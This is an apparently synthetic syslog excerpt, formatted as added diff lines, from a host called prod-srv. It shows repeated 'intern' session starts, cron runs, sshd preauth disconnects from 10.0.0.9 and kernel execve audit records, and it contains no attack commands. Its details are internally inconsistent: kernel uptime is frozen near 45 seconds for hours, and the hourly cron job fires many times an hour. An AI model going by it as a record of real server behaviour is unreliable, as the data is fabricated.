+Nov 25 17:44:30 prod-srv systemd[1]: Started Session 770 of user intern.
+Nov 25 17:45:47 prod-srv CRON[31397]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 17:46:06 prod-srv systemd[1]: Started Session 265 of user intern.
+Nov 25 17:54:18 prod-srv systemd[1]: Started Session 144 of user intern.
+Nov 25 17:54:58 prod-srv systemd[1]: Started Session 430 of user intern.
+Nov 25 17:56:10 prod-srv sshd[30184]: Connection closed by 10.0.0.9 port 50184 [preauth]
+Nov 25 17:57:38 prod-srv systemd[1]: Started Session 667 of user intern.
+Nov 25 17:57:39 prod-srv systemd[1]: Started Session 698 of user intern.
+Nov 25 17:58:23 prod-srv kernel: [   45.643] audit: type=1300 syscall=execve success=yes
+Nov 25 18:02:06 prod-srv systemd[1]: Started Session 126 of user intern.
+Nov 25 18:02:11 prod-srv kernel: [   45.323] audit: type=1300 syscall=execve success=yes
+Nov 25 18:07:39 prod-srv systemd[1]: Started Session 304 of user intern.
+Nov 25 18:10:55 prod-srv sshd[30356]: Connection closed by 10.0.0.9 port 50856 [preauth]
+Nov 25 18:12:33 prod-srv kernel: [   45.499] audit: type=1300 syscall=execve success=yes
+Nov 25 18:13:08 prod-srv sshd[30205]: Connection closed by 10.0.0.9 port 50705 [preauth]
+Nov 25 18:15:14 prod-srv systemd[1]: Started Session 598 of user intern.
+Nov 25 18:15:59 prod-srv systemd[1]: Started Session 260 of user intern.
+Nov 25 18:17:19 prod-srv sshd[30131]: Connection closed by 10.0.0.9 port 50631 [preauth]
+Nov 25 18:17:35 prod-srv systemd[1]: Started Session 395 of user intern.
+Nov 25 18:18:41 prod-srv systemd[1]: Started Session 171 of user intern.
+Nov 25 18:19:16 prod-srv sshd[30013]: Connection closed by 10.0.0.9 port 50513 [preauth]
+Nov 25 18:23:14 prod-srv systemd[1]: Started Session 803 of user intern.
+Nov 25 18:25:25 prod-srv systemd[1]: Started Session 83 of user intern.
+Nov 25 18:26:10 prod-srv systemd[1]: Started Session 508 of user intern.
+Nov 25 18:29:33 prod-srv systemd[1]: Started Session 230 of user intern.
+Nov 25 18:29:59 prod-srv systemd[1]: Started Session 645 of user intern.
+Nov 25 18:31:34 prod-srv kernel: [   45.313] audit: type=1300 syscall=execve success=yes
+Nov 25 18:32:27 prod-srv sshd[30329]: Connection closed by 10.0.0.9 port 50829 [preauth]
+Nov 25 18:33:48 prod-srv CRON[31343]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 18:35:15 prod-srv systemd[1]: Started Session 290 of user intern.
+Nov 25 18:37:40 prod-srv sshd[30196]: Connection closed by 10.0.0.9 port 50196 [preauth]
+Nov 25 18:38:14 prod-srv sshd[30218]: Connection closed by 10.0.0.9 port 50218 [preauth]
+Nov 25 18:44:31 prod-srv systemd[1]: Started Session 445 of user intern.
+Nov 25 18:46:01 prod-srv systemd[1]: Started Session 141 of user intern.
+Nov 25 18:46:23 prod-srv CRON[31203]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 18:48:19 prod-srv kernel: [   45.561] audit: type=1300 syscall=execve success=yes
+Nov 25 18:50:10 prod-srv kernel: [   45.255] audit: type=1300 syscall=execve success=yes
+Nov 25 18:50:20 prod-srv kernel: [   45.576] audit: type=1300 syscall=execve success=yes
+Nov 25 18:51:29 prod-srv sshd[30158]: Connection closed by 10.0.0.9 port 50658 [preauth]
+Nov 25 18:51:30 prod-srv systemd[1]: Started Session 116 of user intern.
+Nov 25 18:54:05 prod-srv kernel: [   45.689] audit: type=1300 syscall=execve success=yes
+Nov 25 18:56:21 prod-srv systemd[1]: Started Session 71 of user intern.
+Nov 25 18:59:42 prod-srv systemd[1]: Started Session 95 of user intern.
+Nov 25 18:59:42 prod-srv systemd[1]: Started Session 217 of user intern.
+Nov 25 19:00:17 prod-srv kernel: [   45.446] audit: type=1300 syscall=execve success=yes
+Nov 25 19:02:13 prod-srv kernel: [   45.677] audit: type=1300 syscall=execve success=yes
+Nov 25 19:02:19 prod-srv kernel: [   45.896] audit: type=1300 syscall=execve success=yes
+Nov 25 19:02:49 prod-srv systemd[1]: Started Session 461 of user intern.
+Nov 25 19:03:36 prod-srv kernel: [   45.741] audit: type=1300 syscall=execve success=yes
+Nov 25 19:07:29 prod-srv kernel: [   45.303] audit: type=1300 syscall=execve success=yes
+Nov 25 19:07:44 prod-srv kernel: [   45.311] audit: type=1300 syscall=execve success=yes
+Nov 25 19:08:46 prod-srv systemd[1]: Started Session 225 of user intern.
+Nov 25 19:11:00 prod-srv systemd[1]: Started Session 499 of user intern.
+Nov 25 19:13:36 prod-srv systemd[1]: Started Session 264 of user intern.
+Nov 25 19:17:08 prod-srv sshd[30237]: Connection closed by 10.0.0.9 port 50237 [preauth]
+Nov 25 19:19:09 prod-srv kernel: [   45.599] audit: type=1300 syscall=execve success=yes
+Nov 25 19:20:32 prod-srv systemd[1]: Started Session 484 of user intern.
+Nov 25 19:26:31 prod-srv sshd[30380]: Connection closed by 10.0.0.9 port 50880 [preauth]
+Nov 25 19:27:27 prod-srv systemd[1]: Started Session 63 of user intern.
+Nov 25 19:30:56 prod-srv CRON[31030]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 19:36:10 prod-srv systemd[1]: Started Session 66 of user intern.
+Nov 25 19:36:23 prod-srv sshd[30026]: Connection closed by 10.0.0.9 port 50526 [preauth]
+Nov 25 19:36:30 prod-srv sshd[30044]: Connection closed by 10.0.0.9 port 50544 [preauth]
+Nov 25 19:38:04 prod-srv sshd[30003]: Connection closed by 10.0.0.9 port 50003 [preauth]
+Nov 25 19:38:22 prod-srv CRON[31295]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 19:38:39 prod-srv sshd[30201]: Connection closed by 10.0.0.9 port 50201 [preauth]
+Nov 25 19:40:18 prod-srv systemd[1]: Started Session 138 of user intern.
+Nov 25 19:40:28 prod-srv systemd[1]: Started Session 125 of user intern.
+Nov 25 19:41:36 prod-srv kernel: [   45.308] audit: type=1300 syscall=execve success=yes
+Nov 25 19:43:11 prod-srv systemd[1]: Started Session 668 of user intern.
+Nov 25 19:43:22 prod-srv kernel: [   45.875] audit: type=1300 syscall=execve success=yes
+Nov 25 19:45:13 prod-srv kernel: [   45.764] audit: type=1300 syscall=execve success=yes
+Nov 25 19:45:51 prod-srv sshd[30462]: Connection closed by 10.0.0.9 port 50462 [preauth]
+Nov 25 19:46:53 prod-srv systemd[1]: Started Session 932 of user intern.
+Nov 25 19:47:08 prod-srv sshd[30473]: Connection closed by 10.0.0.9 port 50473 [preauth]
+Nov 25 19:51:42 prod-srv systemd[1]: Started Session 773 of user intern.
+Nov 25 19:52:47 prod-srv systemd[1]: Started Session 283 of user intern.
+Nov 25 19:54:08 prod-srv systemd[1]: Started Session 666 of user intern.
+Nov 25 19:55:08 prod-srv sshd[30040]: Connection closed by 10.0.0.9 port 50540 [preauth]
+Nov 25 20:02:08 prod-srv systemd[1]: Started Session 680 of user intern.
+Nov 25 20:05:50 prod-srv systemd[1]: Started Session 211 of user intern.
+Nov 25 20:07:10 prod-srv sshd[30335]: Connection closed by 10.0.0.9 port 50835 [preauth]
+Nov 25 20:07:14 prod-srv systemd[1]: Started Session 794 of user intern.
+Nov 25 20:08:14 prod-srv systemd[1]: Started Session 293 of user intern.
+Nov 25 20:12:21 prod-srv systemd[1]: Started Session 593 of user intern.
+Nov 25 20:12:46 prod-srv systemd[1]: Started Session 274 of user intern.
+Nov 25 20:12:58 prod-srv sshd[30318]: Connection closed by 10.0.0.9 port 50818 [preauth]
+Nov 25 20:14:01 prod-srv systemd[1]: Started Session 947 of user intern.
+Nov 25 20:16:33 prod-srv systemd[1]: Started Session 204 of user intern.
+Nov 25 20:19:47 prod-srv sshd[30050]: Connection closed by 10.0.0.9 port 50550 [preauth]
+Nov 25 20:20:27 prod-srv sshd[30062]: Connection closed by 10.0.0.9 port 50562 [preauth]
+Nov 25 20:23:14 prod-srv systemd[1]: Started Session 515 of user intern.
+Nov 25 20:24:14 prod-srv kernel: [   45.080] audit: type=1300 syscall=execve success=yes
+Nov 25 20:30:50 prod-srv sshd[30212]: Connection closed by 10.0.0.9 port 50212 [preauth]
+Nov 25 20:33:21 prod-srv sshd[30355]: Connection closed by 10.0.0.9 port 50355 [preauth]
+Nov 25 20:33:47 prod-srv sshd[30055]: Connection closed by 10.0.0.9 port 50055 [preauth]
+Nov 25 20:35:46 prod-srv systemd[1]: Started Session 503 of user intern.
+Nov 25 20:36:51 prod-srv kernel: [   45.120] audit: type=1300 syscall=execve success=yes
+Nov 25 20:37:14 prod-srv sshd[30360]: Connection closed by 10.0.0.9 port 50860 [preauth]
+Nov 25 20:37:19 prod-srv systemd[1]: Started Session 665 of user intern.
+Nov 25 20:38:14 prod-srv CRON[31163]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 20:38:44 prod-srv systemd[1]: Started Session 102 of user intern.
+Nov 25 20:40:18 prod-srv systemd[1]: Started Session 869 of user intern.
+Nov 25 20:42:57 prod-srv CRON[31011]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 20:43:42 prod-srv CRON[31279]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 20:44:37 prod-srv systemd[1]: Started Session 412 of user intern.
+Nov 25 20:44:49 prod-srv systemd[1]: Started Session 176 of user intern.
+Nov 25 20:44:58 prod-srv systemd[1]: Started Session 322 of user intern.
+Nov 25 20:45:01 prod-srv kernel: [   45.178] audit: type=1300 syscall=execve success=yes
+Nov 25 20:45:35 prod-srv sshd[30452]: Connection closed by 10.0.0.9 port 50452 [preauth]
+Nov 25 20:45:57 prod-srv systemd[1]: Started Session 769 of user intern.
+Nov 25 20:45:58 prod-srv systemd[1]: Started Session 134 of user intern.
+Nov 25 20:47:31 prod-srv sshd[30337]: Connection closed by 10.0.0.9 port 50337 [preauth]
+Nov 25 20:47:36 prod-srv CRON[31059]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 20:49:37 prod-srv kernel: [   45.058] audit: type=1300 syscall=execve success=yes
+Nov 25 20:52:11 prod-srv kernel: [   45.209] audit: type=1300 syscall=execve success=yes
+Nov 25 20:52:20 prod-srv systemd[1]: Started Session 806 of user intern.
+Nov 25 20:56:56 prod-srv systemd[1]: Started Session 87 of user intern.
+Nov 25 20:58:38 prod-srv systemd[1]: Started Session 657 of user intern.
+Nov 25 21:00:29 prod-srv systemd[1]: Started Session 414 of user intern.
+Nov 25 21:05:32 prod-srv systemd[1]: Started Session 618 of user intern.
+Nov 25 21:05:43 prod-srv systemd[1]: Started Session 715 of user intern.
+Nov 25 21:08:46 prod-srv systemd[1]: Started Session 270 of user intern.
+Nov 25 21:09:23 prod-srv kernel: [   45.795] audit: type=1300 syscall=execve success=yes
+Nov 25 21:09:45 prod-srv kernel: [   45.635] audit: type=1300 syscall=execve success=yes
+Nov 25 21:10:25 prod-srv kernel: [   45.814] audit: type=1300 syscall=execve success=yes
+Nov 25 21:12:11 prod-srv systemd[1]: Started Session 151 of user intern.
+Nov 25 21:12:54 prod-srv kernel: [   45.292] audit: type=1300 syscall=execve success=yes
+Nov 25 21:15:19 prod-srv systemd[1]: Started Session 783 of user intern.
+Nov 25 21:18:23 prod-srv kernel: [   45.898] audit: type=1300 syscall=execve success=yes
+Nov 25 21:20:30 prod-srv kernel: [   45.249] audit: type=1300 syscall=execve success=yes
+Nov 25 21:20:35 prod-srv kernel: [   45.193] audit: type=1300 syscall=execve success=yes
+Nov 25 21:21:32 prod-srv systemd[1]: Started Session 761 of user intern.
+Nov 25 21:22:46 prod-srv kernel: [   45.549] audit: type=1300 syscall=execve success=yes
+Nov 25 21:24:18 prod-srv kernel: [   45.019] audit: type=1300 syscall=execve success=yes
+Nov 25 21:24:43 prod-srv CRON[31022]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 21:26:54 prod-srv systemd[1]: Started Session 760 of user intern.
+Nov 25 21:28:12 prod-srv systemd[1]: Started Session 328 of user intern.
+Nov 25 21:30:22 prod-srv kernel: [   45.173] audit: type=1300 syscall=execve success=yes
+Nov 25 21:32:22 prod-srv systemd[1]: Started Session 636 of user intern.
+Nov 25 21:32:23 prod-srv systemd[1]: Started Session 795 of user intern.
+Nov 25 21:34:09 prod-srv sshd[30096]: Connection closed by 10.0.0.9 port 50596 [preauth]
+Nov 25 21:34:34 prod-srv kernel: [   45.475] audit: type=1300 syscall=execve success=yes
+Nov 25 21:35:10 prod-srv systemd[1]: Started Session 606 of user intern.
+Nov 25 21:35:13 prod-srv kernel: [   45.295] audit: type=1300 syscall=execve success=yes
+Nov 25 21:40:07 prod-srv systemd[1]: Started Session 369 of user intern.
+Nov 25 21:42:42 prod-srv kernel: [   45.573] audit: type=1300 syscall=execve success=yes
+Nov 25 21:43:40 prod-srv systemd[1]: Started Session 658 of user intern.
+Nov 25 21:46:32 prod-srv kernel: [   45.198] audit: type=1300 syscall=execve success=yes
+Nov 25 21:49:14 prod-srv sshd[30019]: Connection closed by 10.0.0.9 port 50519 [preauth]
+Nov 25 21:49:55 prod-srv systemd[1]: Started Session 787 of user intern.
+Nov 25 21:50:52 prod-srv kernel: [   45.371] audit: type=1300 syscall=execve success=yes
+Nov 25 21:52:07 prod-srv kernel: [   45.239] audit: type=1300 syscall=execve success=yes
+Nov 25 21:53:28 prod-srv sshd[30085]: Connection closed by 10.0.0.9 port 50585 [preauth]
+Nov 25 21:58:22 prod-srv sshd[30324]: Connection closed by 10.0.0.9 port 50324 [preauth]
+Nov 25 21:58:30 prod-srv systemd[1]: Started Session 591 of user intern.
+Nov 25 22:08:47 prod-srv sshd[30200]: Connection closed by 10.0.0.9 port 50700 [preauth]
+Nov 25 22:09:08 prod-srv kernel: [   45.796] audit: type=1300 syscall=execve success=yes
+Nov 25 22:10:16 prod-srv systemd[1]: Started Session 899 of user intern.
+Nov 25 22:10:26 prod-srv systemd[1]: Started Session 643 of user intern.
+Nov 25 22:14:27 prod-srv systemd[1]: Started Session 197 of user intern.
+Nov 25 22:15:10 prod-srv CRON[31067]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 22:18:46 prod-srv CRON[31071]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 22:19:27 prod-srv kernel: [   45.404] audit: type=1300 syscall=execve success=yes
+Nov 25 22:21:03 prod-srv systemd[1]: Started Session 254 of user intern.
+Nov 25 22:21:10 prod-srv kernel: [   45.259] audit: type=1300 syscall=execve success=yes
+Nov 25 22:21:25 prod-srv systemd[1]: Started Session 181 of user intern.
+Nov 25 22:21:38 prod-srv systemd[1]: Started Session 199 of user intern.
+Nov 25 22:22:29 prod-srv systemd[1]: Started Session 106 of user intern.
+Nov 25 22:24:39 prod-srv systemd[1]: Started Session 422 of user intern.
+Nov 25 22:24:48 prod-srv kernel: [   45.400] audit: type=1300 syscall=execve success=yes
+Nov 25 22:25:17 prod-srv systemd[1]: Started Session 168 of user intern.
+Nov 25 22:26:18 prod-srv kernel: [   45.624] audit: type=1300 syscall=execve success=yes
+Nov 25 22:26:19 prod-srv systemd[1]: Started Session 870 of user intern.
+Nov 25 22:26:34 prod-srv sshd[30326]: Connection closed by 10.0.0.9 port 50826 [preauth]
+Nov 25 22:27:03 prod-srv sshd[30072]: Connection closed by 10.0.0.9 port 50072 [preauth]
+Nov 25 22:28:24 prod-srv systemd[1]: Started Session 939 of user intern.
+Nov 25 22:28:46 prod-srv sshd[30366]: Connection closed by 10.0.0.9 port 50366 [preauth]
+Nov 25 22:29:48 prod-srv CRON[31124]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 22:33:35 prod-srv systemd[1]: Started Session 603 of user intern.
+Nov 25 22:34:14 prod-srv systemd[1]: Started Session 768 of user intern.
+Nov 25 22:34:48 prod-srv kernel: [   45.647] audit: type=1300 syscall=execve success=yes
+Nov 25 22:37:01 prod-srv systemd[1]: Started Session 936 of user intern.
+Nov 25 22:39:05 prod-srv systemd[1]: Started Session 568 of user intern.
+Nov 25 22:44:17 prod-srv CRON[31045]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 22:45:31 prod-srv systemd[1]: Started Session 831 of user intern.
+Nov 25 22:46:25 prod-srv systemd[1]: Started Session 857 of user intern.
+Nov 25 22:47:16 prod-srv systemd[1]: Started Session 96 of user intern.
+Nov 25 22:48:29 prod-srv kernel: [   45.326] audit: type=1300 syscall=execve success=yes
+Nov 25 22:49:06 prod-srv sshd[30240]: Connection closed by 10.0.0.9 port 50740 [preauth]
+Nov 25 22:49:16 prod-srv systemd[1]: Started Session 507 of user intern.
+Nov 25 22:49:32 prod-srv systemd[1]: Started Session 340 of user intern.
+Nov 25 22:54:01 prod-srv systemd[1]: Started Session 58 of user intern.
+Nov 25 22:56:12 prod-srv kernel: [   45.260] audit: type=1300 syscall=execve success=yes
+Nov 25 22:59:27 prod-srv CRON[31192]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 23:00:16 prod-srv CRON[31017]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 23:02:12 prod-srv kernel: [   45.304] audit: type=1300 syscall=execve success=yes
+Nov 25 23:02:54 prod-srv CRON[31329]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 23:05:24 prod-srv sshd[30270]: Connection closed by 10.0.0.9 port 50270 [preauth]
+Nov 25 23:09:20 prod-srv sshd[30358]: Connection closed by 10.0.0.9 port 50358 [preauth]
+Nov 25 23:10:54 prod-srv systemd[1]: Started Session 648 of user intern.
+Nov 25 23:13:34 prod-srv sshd[30226]: Connection closed by 10.0.0.9 port 50226 [preauth]
+Nov 25 23:14:16 prod-srv kernel: [   45.415] audit: type=1300 syscall=execve success=yes
+Nov 25 23:14:32 prod-srv CRON[31178]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 23:14:33 prod-srv systemd[1]: Started Session 767 of user intern.
+Nov 25 23:15:12 prod-srv kernel: [   45.776] audit: type=1300 syscall=execve success=yes
+Nov 25 23:16:55 prod-srv kernel: [   45.081] audit: type=1300 syscall=execve success=yes
+Nov 25 23:17:39 prod-srv systemd[1]: Started Session 890 of user intern.
+Nov 25 23:18:37 prod-srv sshd[30163]: Connection closed by 10.0.0.9 port 50163 [preauth]
+Nov 25 23:20:15 prod-srv kernel: [   45.512] audit: type=1300 syscall=execve success=yes
+Nov 25 23:23:59 prod-srv systemd[1]: Started Session 92 of user intern.
+Nov 25 23:25:21 prod-srv systemd[1]: Started Session 608 of user intern.
+Nov 25 23:25:37 prod-srv systemd[1]: Started Session 402 of user intern.
+Nov 25 23:25:45 prod-srv kernel: [   45.621] audit: type=1300 syscall=execve success=yes
+Nov 25 23:26:17 prod-srv kernel: [   45.183] audit: type=1300 syscall=execve success=yes
+Nov 25 23:26:38 prod-srv systemd[1]: Started Session 203 of user intern.
+Nov 25 23:28:11 prod-srv kernel: [   45.461] audit: type=1300 syscall=execve success=yes
+Nov 25 23:28:22 prod-srv kernel: [   45.266] audit: type=1300 syscall=execve success=yes
+Nov 25 23:28:25 prod-srv sshd[30215]: Connection closed by 10.0.0.9 port 50715 [preauth]
+Nov 25 23:29:03 prod-srv systemd[1]: Started Session 282 of user intern.
+Nov 25 23:30:18 prod-srv systemd[1]: Started Session 362 of user intern.
+Nov 25 23:31:45 prod-srv sshd[30219]: Connection closed by 10.0.0.9 port 50219 [preauth]
+Nov 25 23:32:23 prod-srv kernel: [   45.546] audit: type=1300 syscall=execve success=yes
+Nov 25 23:33:55 prod-srv systemd[1]: Started Session 190 of user intern.
+Nov 25 23:36:33 prod-srv sshd[30038]: Connection closed by 10.0.0.9 port 50538 [preauth]
+Nov 25 23:38:17 prod-srv kernel: [   45.289] audit: type=1300 syscall=execve success=yes
+Nov 25 23:38:24 prod-srv kernel: [   45.478] audit: type=1300 syscall=execve success=yes
+Nov 25 23:38:50 prod-srv kernel: [   45.537] audit: type=1300 syscall=execve success=yes
+Nov 25 23:39:24 prod-srv systemd[1]: Started Session 800 of user intern.
+Nov 25 23:42:58 prod-srv sshd[30176]: Connection closed by 10.0.0.9 port 50676 [preauth]
+Nov 25 23:44:08 prod-srv kernel: [   45.137] audit: type=1300 syscall=execve success=yes
+Nov 25 23:44:45 prod-srv systemd[1]: Started Session 317 of user intern.
+Nov 25 23:45:43 prod-srv kernel: [   45.100] audit: type=1300 syscall=execve success=yes
+Nov 25 23:47:01 prod-srv sshd[30288]: Connection closed by 10.0.0.9 port 50788 [preauth]
+Nov 25 23:47:19 prod-srv systemd[1]: Started Session 605 of user intern.
+Nov 25 23:47:53 prod-srv CRON[31061]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 23:48:25 prod-srv systemd[1]: Started Session 663 of user intern.
+Nov 25 23:51:26 prod-srv CRON[31287]: (root) CMD (run-parts /etc/cron.hourly)
+Nov 25 23:51:46 prod-srv systemd[1]: Started Session 346 of user intern.
+Nov 25 23:53:37 prod-srv systemd[1]: Started Session 547 of user intern.
